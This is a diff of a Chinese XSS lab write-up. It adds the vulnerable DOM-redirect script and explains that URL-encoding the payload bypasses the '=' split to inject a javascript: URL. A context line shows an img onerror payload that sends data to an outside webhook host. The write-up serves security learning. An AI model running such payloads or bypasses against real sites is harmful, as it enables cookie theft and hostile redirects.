@@ -61,7 +61,16 @@ $("#text")[0].innerHTML = '<img src=x onerror="new Image().src=`https://webhook.
 
 ## 4. DOM 跳转
 
-- 前端逻辑：取查询字符串，按 `=` 切割为数组，从下标 1 开始取值，参数名为 `jumpto` 时拼接进 `location` 跳转，未限制协议，可用 `javascript:` 伪协议
+- 前端逻辑：不安全的直接拼接跳转，可使用 JavaScript 伪协议；取查询字符串按 `=` 切割为数组，`target[0].slice(1)` 去掉开头 `?` 后与 `jumpto` 比较，相等就把 `target[1]` 赋给 `location.href`：
+
+```js
+<script>
+    var target = location.search.split("=")
+    if (target[0].slice(1) == "jumpto") {
+        location.href = target[1];
+    }
+</script>
+```
 
 ![DOM 跳转源码](06-dom-jump-code.png)
 
@@ -69,7 +78,7 @@ $("#text")[0].innerHTML = '<img src=x onerror="new Image().src=`https://webhook.
 
 ![禁用 POST](07-dom-jump-get-disabled.png)
 
-- 切片取值限制了输入内容，但切片发生在 URL 解码之前，对 payload 做 URL 编码即可绕开
+- 按 `=` 切割限制了输入内容，但切割发生在 URL 解码之前，对 payload 做 URL 编码即可绕过
 - payload：
 
 ```text
